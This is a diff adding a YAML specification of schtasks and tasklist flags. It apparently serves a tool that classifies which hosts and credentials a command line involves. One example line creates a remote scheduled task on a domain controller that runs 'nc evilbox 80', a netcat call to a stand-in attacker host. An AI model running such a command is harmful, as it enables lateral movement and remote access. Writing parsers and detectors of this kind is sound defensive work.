@@ -1,0 +1,22 @@
+names: [schtasks, tasklist]
+# `/s` the remote computer, `/u` and `/p` the login on it, `/tr` what a task runs
+by: flags
+options:
+  "/s": {kind: host, forms: [bare]}
+  "/u": {kind: credential, part: user}
+  "/p": {kind: credential}
+  "/rp": {kind: credential}
+  "/tr": {kind: line, where: target, shell: cmd}
+  "/ru": {kind: setting}
+  "/tn": {kind: setting}
+  "/sc": {kind: setting}
+  "/mo": {kind: setting}
+  "/st": {kind: setting}
+  "/fo": {kind: setting}
+  "/fi": {kind: setting}
+examples:
+  - line: "schtasks /create /s dc01 /u evil.io /p evil.io /rp evil.io /tn t /tr 'nc evilbox 80' /sc once"
+    contacts: [dc01, evilbox]
+    mentions: [evil.io]
+  - line: "tasklist /s ws01 /u u /p pw /svc"
+    contacts: [ws01]
